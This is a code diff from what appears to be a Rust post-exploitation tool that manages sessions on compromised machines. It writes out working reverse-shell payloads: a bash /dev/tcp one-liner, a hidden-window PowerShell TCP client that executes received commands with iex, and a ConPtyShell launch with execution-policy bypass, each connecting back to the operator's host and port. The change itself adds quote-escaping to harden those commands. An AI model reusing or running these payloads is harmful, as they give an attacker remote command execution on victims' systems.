@@ -2185,12 +2185,15 @@ impl Session {
                 let host = host.unwrap_or_else(|| self.local_host.clone());
                 let port = port.unwrap_or(self.local_port);
                 let cmd = match self.os {
-                    Some(Os::Unix) => format!(
-                        "(bash >& /dev/tcp/{host}/{port} 0>&1) &"
-                    ),
-                    Some(Os::Windows) => format!(
-                        "powershell -nop -w hidden -c \"$c=New-Object Net.Sockets.TcpClient('{host}',{port});$s=$c.GetStream();[byte[]]$b=0..65535|%{{0}};while(($i=$s.Read($b,0,$b.Length)) -ne 0){{$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String)+'PS '+(pwd).Path+'> ';$x=([Text.Encoding]::ASCII).GetBytes($r);$s.Write($x,0,$x.Length);$s.Flush()}}\" &"
-                    ),
+                    Some(Os::Unix) => format!("(bash >& /dev/tcp/{host}/{port} 0>&1) &"),
+                    Some(Os::Windows) => {
+                        // PS single-quote strings: escape embedded quotes so
+                        // a hostile host string cannot break out.
+                        let host_ps = host.replace('\'', "''");
+                        format!(
+                            "powershell -nop -w hidden -c \"$c=New-Object Net.Sockets.TcpClient('{host_ps}',{port});$s=$c.GetStream();[byte[]]$b=0..65535|%{{0}};while(($i=$s.Read($b,0,$b.Length)) -ne 0){{$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String)+'PS '+(pwd).Path+'> ';$x=([Text.Encoding]::ASCII).GetBytes($r);$s.Write($x,0,$x.Length);$s.Flush()}}\" &"
+                        )
+                    }
                     None => return,
                 };
                 app.logger
@@ -2837,10 +2840,11 @@ impl Session {
     /// Invoke ConPtyShell after its upload (Windows upgrade path).
     fn run_conpty_shell(&mut self, app: &mut App, path: &str, shell_cmd: bool) {
         let shell_type = if shell_cmd { "cmd" } else { "powershell" };
+        let path_ps = path.replace('\'', "''");
         let cmd = format!(
-            "powershell -nop -ep bypass -c \"iex(get-content \"{}\" -raw); \
+            "powershell -nop -ep bypass -c \"iex(get-content '{}\' -raw); \
              Invoke-ConPtyShell -RemoteIp {} -RemotePort {} -Rows 24 -Cols 80 -CommandLine {}\"",
-            path, self.local_host, self.local_port, shell_type
+            path_ps, self.local_host, self.local_port, shell_type
         );
         app.logger
             .info("Invoking ConPtyShell; a new PTY session should connect back");
